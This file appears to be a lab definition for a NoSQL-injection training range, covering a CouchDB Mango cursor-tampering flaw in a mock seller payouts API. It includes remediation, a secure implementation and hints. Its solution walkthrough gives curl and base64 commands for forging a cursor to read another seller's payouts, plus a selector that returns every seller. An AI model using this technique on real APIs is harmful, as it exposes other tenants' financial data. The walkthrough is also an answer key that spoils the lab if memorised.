@@ -1,0 +1,81 @@
+# REST-08: The cursor knows too much. Lab data for the NoSQLi Range academy.
+id: REST-08
+order: 30
+title: The cursor knows too much
+category: rest-api
+technique: engine
+api: rest
+api_entry: http://127.0.0.1:8680/api/v2 (OpenAPI document /api/v2/openapi.json)
+difficulty: Advanced
+engine: couchdb
+engine_version: CouchDB 3.5.3 (Mango)
+cwe:
+  primary: CWE-943
+  related: [CWE-472, CWE-639]
+summary: The Seller Hub payouts API pages with a cursor that carries the whole CouchDB Mango selector, and trusts it when it comes back.
+scenario: >-
+  Sellers list their payouts ten at a time with GET /api/v2/seller/payouts. Each page has a "next" value to pass as
+  cursor for the next page; the OpenAPI document calls it opaque. You are Copperleaf Home (S-1043). Northwind
+  Pottery ({northwind}) is another seller.
+objective: Make the payouts API return Northwind Pottery's payouts.
+application:
+  feature: Seller Hub payouts with cursor paging (app API v2, CouchDB)
+  route: GET /api/v2/seller/payouts?cursor=…
+  vulnerable_parameter: cursor (base64url JSON)
+  other_parameters: []
+  query_context: The decoded cursor's selector and bookmark are sent to CouchDB _find as they are
+  start: /developers
+query:
+  vulnerable: |-
+    POST /nm2_sellerhub_rest08/_find {"selector": {"type": "payout", "seller_id": "S-1187"}, "limit": 10}
+  secure: |-
+    POST /nm2_sellerhub_rest08/_partition/S-1043/_find {"selector": {"type": "payout"}, "limit": 10, "bookmark": "<from a signed cursor>"}
+learning_objectives:
+  - Decode, change and re-encode a pagination cursor.
+  - Know CouchDB Mango _find, bookmarks and partitions.
+prerequisites:
+  - CDB-01 helps.
+accounts:
+  - {username: seller@copperleaf.example, password: Copperleaf-2026, role: Seller S-1043 Copperleaf Home (you)}
+completion:
+  rule: target_documents_returned
+  condition: The payouts API returned Northwind Pottery's payouts to another seller.
+  evidence: The shop reports the ids of the payout documents it returned; the validator compares them with Northwind Pottery's documents.
+reset:
+  procedure: Deletes and recreates the partitioned CouchDB database nm2_sellerhub_rest08 with a new member password, and rebuilds nm2_lab_rest08. Your progress is kept.
+  scope: [mongodb, couchdb]
+secure_implementation:
+  reference: services/shop/src/features/api.js (region NM2:REST-08 secure, payoutsPage)
+  summary: The cursor is signed and carries CouchDB's bookmark only; the selector is built on the server and the query runs in the seller's partition.
+code:
+  region: NM2:REST-08
+  vulnerable: services/shop/src/vulnerable/rest08-payout-cursor.js
+  secure: services/shop/src/features/api.js
+source_to_sink:
+  - "Source: cursor in the query string of GET /api/v2/seller/payouts."
+  - "Sink: couch.post('/<db>/_find', { selector: JSON.parse(base64url(cursor)).selector, … })."
+  - "Observed: the payouts in the JSON response."
+root_cause: Query state that should stay on the server is round-tripped through the client and trusted when it comes back.
+remediation:
+  - Keep cursors opaque and integrity-protected (signed or stored server-side); carry only position data such as the bookmark.
+  - Rebuild the tenant scope on the server for every page, ideally as a partitioned query.
+hints:
+  - The next value looks random. Is it?
+  - It is base64url. Decode it.
+  - Change the seller in the selector, drop the bookmark and encode it again.
+solution:
+  walkthrough:
+    - text: 'Sign in as the seller in the browser where you launched the lab and copy the Cookie header of any NexaMart2 request into $C. Get the first page and its next value:'
+      code: |-
+        curl -s -H "Cookie: $C" http://127.0.0.1:8680/api/v2/seller/payouts
+    - text: 'Decode next (base64url):'
+      code: |-
+        echo '<next>' | tr '_-' '/+' | base64 -d
+        {"selector":{"type":"payout","seller_id":"S-1043"},"bookmark":"g1AAAA…"}
+    - text: 'Change the seller, drop the bookmark, encode it again and send it as cursor:'
+      code: |-
+        CUR=$(printf '{"selector":{"type":"payout","seller_id":"S-1187"}}' | base64 -w0 | tr '/+' '_-' | tr -d '=')
+        curl -s -H "Cookie: $C" "http://127.0.0.1:8680/api/v2/seller/payouts?cursor=$CUR"
+    - text: Northwind Pottery's payouts (amounts, bank account digits) come back and the lab is solved. {"seller_id":{"$gt":null}} returns every seller. In the secure build an edited cursor gets 400.
+database_notes: 'A Mango bookmark encodes where the previous page ended for one query; a new selector starts again from the first match. In CouchDB collation null sorts first, so {"$gt": null} matches any seller id.'
+regression_test: tests/e2e/test_labs.py::test_exploit[REST-08-vulnerable]
